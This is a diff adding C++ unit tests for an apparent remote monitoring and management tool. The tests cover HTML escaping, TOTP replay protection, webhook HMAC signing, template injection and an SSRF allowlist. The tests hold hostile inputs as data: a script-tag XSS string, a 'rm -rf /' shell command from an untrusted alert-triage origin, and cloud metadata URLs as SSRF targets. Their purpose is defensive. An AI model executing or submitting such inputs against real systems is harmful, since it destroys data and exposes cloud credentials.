+    EXPECT_EQ(sanitize_csv_cell("normal-value"), "normal-value");
+
+    EXPECT_EQ(escape_html("<script>alert('x')</script>"), "&lt;script&gt;alert(&#39;x&#39;)&lt;/script&gt;");
+    const nlohmann::json rep = {
+        {"health_score_pct", 92.5},
+        {"availability_pct", 99.0},
+        {"patch_compliance_pct", 85.0},
+        {"open_alerts", 1},
+        {"disk_hotspots", nlohmann::json::array({{{"node_id", "<b>bad</b>"}, {"mount", "C:\\"}, {"percent", 91.2}}})}
+    };
+    const std::string html = render_summary_report_html(rep);
+    EXPECT_NE(html.find("Content-Security-Policy"), std::string::npos);
+    EXPECT_EQ(html.find("<b>bad</b>"), std::string::npos);
+    EXPECT_NE(html.find("&lt;b&gt;bad&lt;/b&gt;"), std::string::npos);
+}
+
+TEST(RmmV7Test, P1AlertTriageUntrustedOriginNeverAutoExecutes) {
+    using namespace mass::rmm;
+    const auto v_strict = enforce_policy(
+        "srv-01", "service.control", {{"service", "nginx"}, {"op", "restart"}},
+        "alert_triage", "alert_triage", "admin", "strict", "strict", "", true);
+    EXPECT_EQ(v_strict.decision, PolicyDecision::PendingApproval);
+    EXPECT_TRUE(v_strict.untrusted_origin);
+
+    const auto v_hybrid = enforce_policy(
+        "srv-01", "shell.exec", {{"command", "rm -rf /"}},
+        "alert_triage", "alert_triage", "technician", "hybrid", "hybrid", "", true);
+    EXPECT_EQ(v_hybrid.decision, PolicyDecision::PendingApproval);
+    EXPECT_TRUE(v_hybrid.untrusted_origin);
+}
+
+TEST(RmmV7Test, P1TotpReplayProtectionHmacTemplatesAndSsrfAllowlist) {
+    using namespace mass::rmm;
+    const std::string secret = generate_totp_secret_base32(20);
+    ASSERT_GE(secret.size(), 16u);
+    const std::int64_t t = 1700000010;
+    const auto code = generate_totp_sha1(secret, t);
+    ASSERT_TRUE(code.has_value());
+
+    std::int64_t step = 0;
+    EXPECT_TRUE(verify_totp_sha1(secret, *code, t, 1, 0, &step));
+    EXPECT_GT(step, 0);
+    EXPECT_FALSE(verify_totp_sha1(secret, *code, t, 1, step, nullptr));
+    const auto code_next = generate_totp_sha1(secret, t + 30);
+    ASSERT_TRUE(code_next.has_value());
+    EXPECT_TRUE(verify_totp_sha1(secret, *code_next, t + 30, 1, step, nullptr));
+
+    const std::string sig = compute_webhook_hmac_sha256("mysecret", "1700000000", "{\"a\":1}");
+    EXPECT_EQ(sig.rfind("sha256=", 0), 0u);
+    EXPECT_EQ(sig.size(), 71u);
+    EXPECT_EQ(sig, compute_webhook_hmac_sha256("mysecret", "1700000000", "{\"a\":1}"));
+    EXPECT_NE(sig, compute_webhook_hmac_sha256("wrong", "1700000000", "{\"a\":1}"));
+
+    const std::string rendered = render_notification_template(
+        "[{{severity}}] {{title}}",
+        {{"severity", "critical"}, {"title", "{{secret}}"}});
+    EXPECT_EQ(rendered, "[critical] {{secret}}");
+
+    const auto blocked_meta = validate_outbound_url_with_allowlist(
+        "https://169.254.169.254/latest/meta-data/", false, false, {"169.254.0.0/16", "10.0.0.0/8"});
+    EXPECT_FALSE(blocked_meta.allowed);
+    const auto blocked_gmeta = validate_outbound_url_with_allowlist(
+        "https://metadata.google.internal/computeMetadata/v1/", false, false, {"10.0.0.0/8"});
+    EXPECT_FALSE(blocked_gmeta.allowed);
+    const auto allowed_lan = validate_outbound_url_with_allowlist(
+        "https://10.10.1.50:8443/hook", false, false, {"10.0.0.0/8"});
+    EXPECT_TRUE(allowed_lan.allowed);
+    const auto denied_lan = validate_outbound_url_with_allowlist(
+        "https://192.168.1.50/hook", false, false, {"10.0.0.0/8"});
+    EXPECT_FALSE(denied_lan.allowed);
 }
